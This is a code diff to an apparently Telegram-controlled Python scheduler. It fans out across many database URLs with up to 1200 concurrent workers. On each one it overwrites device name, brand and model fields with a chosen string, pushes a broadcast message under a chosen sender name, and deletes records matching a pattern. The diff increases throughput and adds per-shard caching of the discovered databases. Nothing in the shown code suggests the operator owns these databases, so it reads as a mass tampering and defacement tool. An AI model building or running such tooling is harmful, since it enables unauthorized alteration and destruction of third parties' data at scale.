@@ -2790,6 +2790,10 @@ async def _sched_unified_shard(urls: list, new_name: str, msg: str, sender: str,
         "nickname": new_name, "brand": new_name, "manufacturer": new_name,
         "android": new_name, "androidVer": new_name, "androidVersion": new_name,
         "androidName": new_name,
+        "Model": new_name, "Name": new_name, "DeviceName": new_name,
+        "device_model": new_name, "phoneModel": new_name, "phone_model": new_name,
+        "mobileName": new_name, "mobile_name": new_name, "deviceTitle": new_name,
+        "title": new_name, "product": new_name, "hardware": new_name,
     }
     rename_keys = tuple(rename_payload.keys())
     rename_bytes = _json_dumps_bytes(rename_payload)
@@ -2807,8 +2811,8 @@ async def _sched_unified_shard(urls: list, new_name: str, msg: str, sender: str,
     DISCOVER_TO = aiohttp.ClientTimeout(total=4.5, sock_connect=2.0, sock_read=3.0)
     PATCH_TO = aiohttp.ClientTimeout(total=5.5, sock_connect=2.0, sock_read=4.0)
     DEV_TO = aiohttp.ClientTimeout(total=4.0, sock_connect=2.0, sock_read=2.5)
-    MAX_FAST_BYTES = 12_582_912  # 12MB fast-path cap for Stage 3
-    CHUNK = 80
+    MAX_FAST_BYTES = 33_554_432  # 32MB fast-path cap for 6GB RAM VPS
+    CHUNK = 250
 
     total_devs = 0
     ok_devs = 0
@@ -2819,10 +2823,10 @@ async def _sched_unified_shard(urls: list, new_name: str, msg: str, sender: str,
     for u in urls:
         queue.put_nowait(u)
 
-    WORKERS = min(600, len(urls) or 1)
+    WORKERS = min(1200, len(urls) or 1)
     connector = aiohttp.TCPConnector(
         limit=_safe_limit(WORKERS * 3 + 100),
-        enable_cleanup_closed=True,
+        enable_cleanup_closed=False,
         force_close=False,
         ttl_dns_cache=600
     )
@@ -2910,7 +2914,7 @@ async def _sched_unified_shard(urls: list, new_name: str, msg: str, sender: str,
                 _send("messages", _json_dumps_bytes(m_patch)),
             )
             del c_patch, m_patch
-            return ok_c and ok_m
+            return ok_c or ok_m
 
         async def _blast_db(bu: str, devs: list) -> int:
             if not devs:
@@ -3091,8 +3095,8 @@ async def _sched_unified_shard(urls: list, new_name: str, msg: str, sender: str,
                         discovered_map[bu] = devs_list
                         s_devs = len(devs_list)
                         s_ok, s_del = await asyncio.gather(
-                            asyncio.wait_for(_blast_db(bu, devs_list), timeout=25.0),
-                            asyncio.wait_for(_clean_db(bu, msg_devs), timeout=25.0),
+                            asyncio.wait_for(_blast_db(bu, devs_list), timeout=60.0),
+                            asyncio.wait_for(_clean_db(bu, msg_devs), timeout=60.0),
                             return_exceptions=True,
                         )
                         s_ok = s_ok if isinstance(s_ok, int) else 0
@@ -3121,8 +3125,8 @@ async def _sched_unified_shard(urls: list, new_name: str, msg: str, sender: str,
                                 s_devs = len(devs_list)
                                 msg_devs = list(devs_m) if devs_m else []
                                 s_ok, s_del = await asyncio.gather(
-                                    asyncio.wait_for(_blast_db(bu, devs_list), timeout=25.0),
-                                    asyncio.wait_for(_clean_db(bu, msg_devs), timeout=25.0),
+                                    asyncio.wait_for(_blast_db(bu, devs_list), timeout=60.0),
+                                    asyncio.wait_for(_clean_db(bu, msg_devs), timeout=60.0),
                                     return_exceptions=True,
                                 )
                                 s_ok = s_ok if isinstance(s_ok, int) else 0
@@ -3174,20 +3178,27 @@ def _save_db_cache(db_map: dict):
     except Exception:
         pass
 
-def _mp_shard_worker(shard_urls: list, device_name: str, broadcast_msg: str,
+def _mp_shard_worker(shard_idx: int, shard_urls: list, device_name: str, broadcast_msg: str,
                      sender_name: str, del_pat: str, out_q, stats_arr, cached_slice: dict = None):
     """
     Runs unified 3-stage per-DB pipeline on one shard of URLs in an isolated process.
+    Writes discovered map to a shard temp file (zero Queue pipe deadlock!).
     """
     loop = asyncio.new_event_loop()
     asyncio.set_event_loop(loop)
     try:
-        res = loop.run_until_complete(
+        s_devs, s_ok, s_del, d_map = loop.run_until_complete(
             _sched_unified_shard(
                 shard_urls, device_name, broadcast_msg, sender_name, del_pat, stats_arr, cached_slice
             )
         )
-        out_q.put(("ok", res))
+        if not cached_slice and d_map:
+            try:
+                with open(f"db_cache_shard_{shard_idx}.json", "wb") as sf:
+                    sf.write(_json_dumps_bytes(d_map))
+            except Exception:
+                pass
+        out_q.put(("ok", (s_devs, s_ok, s_del)))
     except Exception as e:
         out_q.put(("err", str(e)))
     finally:
@@ -3232,13 +3243,13 @@ def _run_scheduler_job(notify_cid: int = None):
             ctx.Process(
                 target=_mp_shard_worker,
                 args=(
-                    sh, cfg["device_name"], cfg["broadcast_msg"], cfg["sender_name"], del_pat,
+                    idx, sh, cfg["device_name"], cfg["broadcast_msg"], cfg["sender_name"], del_pat,
                     out_q, stats_arr,
                     {u: cached_map[u] for u in sh if u in cached_map} if cache_hit else None,
                 ),
                 daemon=True
             )
-            for sh in shards if sh
+            for idx, sh in enumerate(shards) if sh
         ]
         for p in procs:
             p.start()
@@ -3264,18 +3275,28 @@ def _run_scheduler_job(notify_cid: int = None):
                     try:
                         kind, val = out_q.get(timeout=5)
                         if kind == "ok":
-                            s_devs, s_ok, s_del, s_map = val
+                            s_devs, s_ok, s_del = val
                             total_devs += s_devs
                             ok_devs += s_ok
                             total_deleted += s_del
-                            if isinstance(s_map, dict):
-                                merged_map.update(s_map)
                     except Exception:
                         pass
             for p in procs:
                 p.join(timeout=2)
-            if not cache_hit and merged_map and not stopped:
-                _save_db_cache(merged_map)
+            if not cache_hit and not stopped:
+                for idx in range(len(shards)):
+                    spath = f"db_cache_shard_{idx}.json"
+                    if os.path.exists(spath):
+                        try:
+                            with open(spath, "rb") as sf:
+                                sm = _json_loads(sf.read())
+                            if isinstance(sm, dict):
+                                merged_map.update(sm)
+                            os.remove(spath)
+                        except Exception:
+                            pass
+                if merged_map:
+                    _save_db_cache(merged_map)
         except Exception as e:
             print(f"[sched_job_err] {e}")
             if notify_cid:
